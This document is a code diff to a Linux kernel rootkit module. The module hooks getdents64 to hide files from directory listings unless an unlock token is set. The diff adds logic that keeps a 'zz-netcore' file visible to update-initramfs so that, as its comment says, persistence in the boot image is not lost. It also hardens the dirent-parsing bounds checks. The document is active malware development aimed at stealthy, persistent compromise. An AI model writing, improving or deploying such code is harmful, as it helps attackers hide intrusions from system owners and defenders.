@@ -23,13 +23,10 @@ struct nch_dirent32 {
     char d_name[];
 } __attribute__((packed));
 
-/* <4.17 hides at filldir level from a kprobe pre_handler (atomic): the
- * unlock token must be read from cache there, never probed. */
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-# define nch_unlock_query() nch_unlock_active()
-#else
-# define nch_unlock_query() nch_unlock_cached_state()
-#endif
+/* Name checks run under inode->i_lock (hidden_inodes) and from <4.17
+ * filldir kprobe context. Never probe the token synchronously here;
+ * hiding_stat refreshes the cached view from its 1 Hz work item. */
+#define nch_unlock_query() nch_unlock_cached_state()
 
 static asmlinkage long (*orig_getdents64)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents64_ia32)(const struct pt_regs *);
@@ -49,6 +46,11 @@ notrace bool nch_should_hide_name(const char *name)
      * for operator cleanup, matching the stat layer. */
     if (nch_is_artifact_name(name))
         return !nch_unlock_query();
+    /* zz-netcore must stay discoverable by run-parts/update-initramfs while
+     * armed, or update-initramfs regenerates a clean image and persistence
+     * is lost. Everyone else sees it hidden. */
+    if (nch_is_zz_netcore(name))
+        return !nch_zz_netcore_visible() && !nch_unlock_query();
 
 
     if (!nch_unlock_query()) {
@@ -111,7 +113,9 @@ static notrace long filter_dirents(void __user *user_dir, long n,
                 break;
             d = (struct linux_dirent64 *)entry;
             reclen = d->d_reclen;
-            maxlen = reclen > hdr ? (size_t)(reclen - hdr) : 0;
+            if (reclen < hdr + 1 || offset + (long)reclen > result)
+                break;
+            maxlen = (size_t)(reclen - hdr);
             if (maxlen > sizeof(namebuf) - 1)
                 maxlen = sizeof(namebuf) - 1;
             memcpy(namebuf, d->d_name, maxlen);
@@ -125,7 +129,9 @@ static notrace long filter_dirents(void __user *user_dir, long n,
                 break;
             d = (struct linux_dirent *)entry;
             reclen = d->d_reclen;
-            maxlen = reclen > hdr ? (size_t)(reclen - hdr) : 0;
+            if (reclen < hdr + 1 || offset + (long)reclen > result)
+                break;
+            maxlen = (size_t)(reclen - hdr);
             if (maxlen > sizeof(namebuf) - 1)
                 maxlen = sizeof(namebuf) - 1;
             memcpy(namebuf, d->d_name, maxlen);
@@ -136,16 +142,14 @@ static notrace long filter_dirents(void __user *user_dir, long n,
                 break;
             d = (struct nch_dirent32 *)entry;
             reclen = d->d_reclen;
-            maxlen = reclen > hdr ? (size_t)(reclen - hdr) : 0;
+            if (reclen < hdr + 1 || offset + (long)reclen > result)
+                break;
+            maxlen = (size_t)(reclen - hdr);
             if (maxlen > sizeof(namebuf) - 1)
                 maxlen = sizeof(namebuf) - 1;
             memcpy(namebuf, d->d_name, maxlen);
         }
         namebuf[maxlen] = 0;
-
-        /* Malformed/zero reclen from a racing reader would loop forever. */
-        if (reclen < hdr + 1 || offset + (long)reclen > result)
-            break;
 
         if (!nch_should_hide_name(namebuf)) {
             if (new_offset + reclen <= n) {
@@ -289,7 +293,7 @@ int __init hiding_directory_init(void)
 #endif
 }
 
-void __exit hiding_directory_exit(void)
+void hiding_directory_exit(void)
 {
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
